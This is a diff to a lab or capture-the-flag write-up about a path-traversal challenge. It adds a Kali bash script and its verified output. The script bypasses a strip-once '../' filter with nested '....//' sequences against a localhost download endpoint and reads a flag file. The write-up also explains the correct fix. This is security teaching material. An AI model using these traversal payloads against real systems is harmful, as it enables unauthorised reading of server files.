@@ -130,6 +130,40 @@ $ python3 solves/s18_traversal.py
 
 **Why it works:** `str.replace` makes one left-to-right pass and doesn't re-scan the result, so removing a pattern can *create* a new instance of it. A correct fix resolves the final path (`Path(base, name).resolve()`) and checks it is still inside `base`.
 
+### Kali terminal solution
+
+The same lab challenge solved from a Kali Linux terminal with standard tools (verified: the script below is run by `run_all.py` and must print the flag, see `RESULTS.md`).
+
+<!-- BEGIN demo-kali s18 -->
+_File: `challenges/web/scripts/lab/solves/s18_traversal.sh` (run from `solves/`)_
+
+```bash
+#!/usr/bin/env bash
+# 18 Path traversal from a Kali terminal: plain ../ is stripped once, so ....// collapses into ../ (curl --path-as-is not needed: it's a parameter).
+set -eu            # (no pipefail: `cmd | head` would abort on SIGPIPE)
+U=http://localhost:5000/files/download
+for n in ../../secret/traversal_flag.txt ..././downloads/report.txt ....//....//secret/traversal_flag.txt; do
+  printf '%-42s -> %s\n' "$n" "$(curl -s -o /tmp/wk/w18 -w '%{http_code}' -G $U --data-urlencode "name=$n")"
+done
+cat /tmp/wk/w18; echo
+echo "[+] FLAG: $(grep -ao 'FLAG{[^}]*}' /tmp/wk/w18 | head -1)"
+```
+<!-- END demo-kali s18 -->
+
+Output of the verified run:
+
+<!-- BEGIN demo-kali-output s18 -->
+```text
+$ bash solves/s18_traversal.sh
+../../secret/traversal_flag.txt            -> 404
+..././downloads/report.txt                 -> 200
+....//....//secret/traversal_flag.txt      -> 200
+FLAG{strip_once_bypass_twice}
+
+[+] FLAG: FLAG{strip_once_bypass_twice}
+```
+<!-- END demo-kali-output s18 -->
+
 ## Troubleshooting and advanced approaches
 
 ### Common mistakes and dead ends
